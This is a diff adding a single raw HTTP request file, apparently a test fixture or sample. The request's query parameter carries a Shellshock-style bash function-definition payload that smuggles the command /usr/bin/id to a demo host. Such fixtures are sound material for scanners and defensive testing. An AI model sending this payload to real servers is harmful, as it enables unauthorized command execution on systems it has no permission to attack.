@@ -1,0 +1,4 @@
+GET /a?name=()%20{%20:\u003B}\u003B%20/usr/bin/id HTTP/1.1
+Host: demo.example.com
+Connection: close
+
